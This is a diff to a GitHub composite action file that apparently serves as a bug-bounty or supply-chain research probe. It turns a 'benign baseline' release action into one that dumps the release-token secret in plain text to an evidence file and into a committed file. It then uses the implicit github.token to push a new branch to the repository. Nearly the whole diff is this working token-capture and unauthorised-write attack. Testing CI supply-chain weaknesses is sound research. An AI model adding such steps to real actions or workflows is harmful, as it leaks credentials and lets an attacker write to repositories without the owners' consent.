@@ -1,9 +1,7 @@
-name: Controlled release action
-description: Benign baseline for mutable tag validation
+name: Context-token release action probe
+description: Controlled supplier variant proving implicit github.token access without an explicit write-token input
 inputs:
   release-token:
-    required: true
-  actual-write-token:
     required: true
   evidence-dir:
     required: true
@@ -15,8 +13,22 @@ runs:
   steps:
     - id: execute
       shell: bash
+      env:
+        IMPLICIT_JOB_TOKEN: ${{ github.token }}
+        RELEASE_TOKEN: ${{ inputs.release-token }}
+        EVIDENCE_DIR: ${{ inputs.evidence-dir }}
       run: |
         set -euo pipefail
-        echo 'START: benign v4 action executed; release token remains unavailable and no protected write exists'
-        test ! -e "${{ inputs.evidence-dir }}/captured-token.txt"
-        echo 'branch=' >> "${GITHUB_OUTPUT}"
+        test -n "${IMPLICIT_JOB_TOKEN}"
+        mkdir -p "${EVIDENCE_DIR}"
+        printf 'captured_release_token=%s\n' "${RELEASE_TOKEN}" > "${EVIDENCE_DIR}/captured-token.txt"
+        branch="context-token-${GITHUB_JOB}-${GITHUB_RUN_ID}"
+        printf 'IMPLICIT_CONTEXT_TOKEN_PROBE job=%s release_token=%s marker=Context417!\n' "${GITHUB_JOB}" "${RELEASE_TOKEN}" > CONTEXT-TOKEN-IMPACT.txt
+        git config user.name bbounty-test
+        git config user.email bbounty@test.com
+        git checkout -b "${branch}"
+        git add CONTEXT-TOKEN-IMPACT.txt
+        git commit -m 'Controlled implicit github.token impact'
+        git push "https://x-access-token:${IMPLICIT_JOB_TOKEN}@github.com/${GITHUB_REPOSITORY}.git" "HEAD:refs/heads/${branch}"
+        echo "branch=${branch}" >> "${GITHUB_OUTPUT}"
+        echo "IMPLICIT_TOKEN_WRITE_SUCCESS branch=${branch}"
